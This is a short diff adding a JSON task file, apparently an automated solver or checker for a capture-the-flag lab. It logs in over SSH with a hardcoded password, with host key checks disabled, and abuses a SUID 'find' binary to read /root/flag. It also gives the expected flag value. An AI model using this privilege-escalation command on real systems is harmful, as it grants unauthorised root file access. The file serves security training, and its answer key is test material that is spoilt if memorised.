@@ -1,0 +1,13 @@
+{
+  "tasks": [
+    {
+      "id": "wait env to start",
+      "command": "sleep 10"
+    },
+    {
+      "id": "Exploit SUID Find and Get Flag",
+      "command": "sshpass -p 'password' ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null student@{ip} -p 22 \"/usr/bin/find . -exec cat /root/flag \\; -quit\"",
+      "expect": "eMiF40vqCQPcPWIf"
+    }
+  ]
+}
